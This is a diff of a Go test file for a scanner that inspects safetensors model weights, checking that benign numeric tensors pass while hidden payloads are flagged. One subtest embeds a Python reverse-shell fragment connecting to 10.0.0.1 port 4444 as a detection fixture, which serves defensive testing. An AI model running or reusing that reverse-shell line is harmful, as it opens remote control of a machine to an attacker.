@@ -193,3 +193,99 @@ func TestCleanRandomWeightsHaveZeroFalsePositives(t *testing.T) {
 		t.Fatalf("notes %q lack bounded weight-scan statement", r.Notes)
 	}
 }
+
+// TestCleanNumericTensorsNotFlaggedAsPrintableRun verifies #371: benign
+// structured numeric tensors that map into printable ASCII bytes (clustered
+// BF16 LayerNorm weights, F8_E8M0 MXFP8 block exponent scale tensors spanning
+// multiple scale bands, and clustered F32 weights) do not trigger
+// weight-printable-run, while a real payload embedded inside or adjacent to
+// an F8_E8M0 scale run is still caught as LEAD.
+func TestCleanNumericTensorsNotFlaggedAsPrintableRun(t *testing.T) {
+	t.Run("clustered BF16 LayerNorm weights PASS", func(t *testing.T) {
+		// Models vision.norm.weight (~0.05 in BF16: high byte 0x3d '=' and
+		// mantissa bytes across 0x46..0x6a 'F'..'j', ~300 consecutive elements
+		// = 600-byte printable ASCII run in raw).
+		data := make([]byte, 4096)
+		for i := 0; i < 600; i += 2 {
+			data[100+i] = byte(0x46 + ((i / 2) % 36)) // printable mantissa
+			data[100+i+1] = 0x3d                      // '=' exponent byte
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Pass {
+			t.Fatalf("BF16 LayerNorm weights flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
+		}
+	})
+
+	t.Run("F8_E8M0 MXFP8 block exponent scales across multiple tensors PASS", func(t *testing.T) {
+		// Adjacent F8_E8M0 scale tensors whose combined printable run spans
+		// 12+ distinct exponent bytes ('o'..'z') across 32 KiB, while every
+		// local 512-byte window clusters around 3-4 exponents.
+		rng := rand.New(rand.NewSource(7))
+		bands := [][]byte{
+			{'o', 'p', 'q'},
+			{'r', 's', 't', 'u'},
+			{'v', 'w', 'x'},
+			{'w', 'x', 'y', 'z'},
+		}
+		data := make([]byte, 0, 32768)
+		for _, band := range bands {
+			for i := 0; i < 8192; i++ {
+				// Dominant center scale (~75%) with adjacent exponents (~25%).
+				if rng.Intn(4) != 0 {
+					data = append(data, band[1])
+				} else {
+					data = append(data, band[rng.Intn(len(band))])
+				}
+			}
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Pass {
+			t.Fatalf("F8_E8M0 scale tensors flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
+		}
+	})
+
+	t.Run("clustered F32 weights with printable exponent byte PASS", func(t *testing.T) {
+		// Positive F32 weights ~0.5..1.5 have byte 3 in 0x3e..0x3f ('>'..'?').
+		// A 600-byte raw run (150 elements) where all bytes happen to be
+		// printable ASCII is rejected by stride-4 exponent-lane dominance.
+		data := make([]byte, 4096)
+		for i := 0; i < 600; i += 4 {
+			data[100+i] = byte(0x30 + ((i / 4) % 40))
+			data[100+i+1] = byte(0x41 + ((i / 4) % 26))
+			data[100+i+2] = byte(0x61 + ((i / 4) % 26))
+			data[100+i+3] = 0x3f // '?'
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Pass {
+			t.Fatalf("clustered F32 weights flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
+		}
+	})
+
+	t.Run("real cleartext payload hidden inside F8_E8M0 scale run still LEADs", func(t *testing.T) {
+		data := bytes.Repeat([]byte{'s'}, 8192)
+		payload := bytes.Repeat([]byte("import socket,os,subprocess; s=socket.create_connection(('10.0.0.1',4444)); os.dup2(s.fileno(),0)\n"), 6)
+		copy(data[4000:], payload[:560])
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("embedded payload inside scale run missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
+
+	t.Run("hex-encoded payload still LEADs", func(t *testing.T) {
+		rng := rand.New(rand.NewSource(99))
+		hexChars := "0123456789abcdef"
+		data := make([]byte, 4096)
+		for i := 0; i < 600; i++ {
+			data[128+i] = hexChars[rng.Intn(16)]
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("hex payload missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
+}
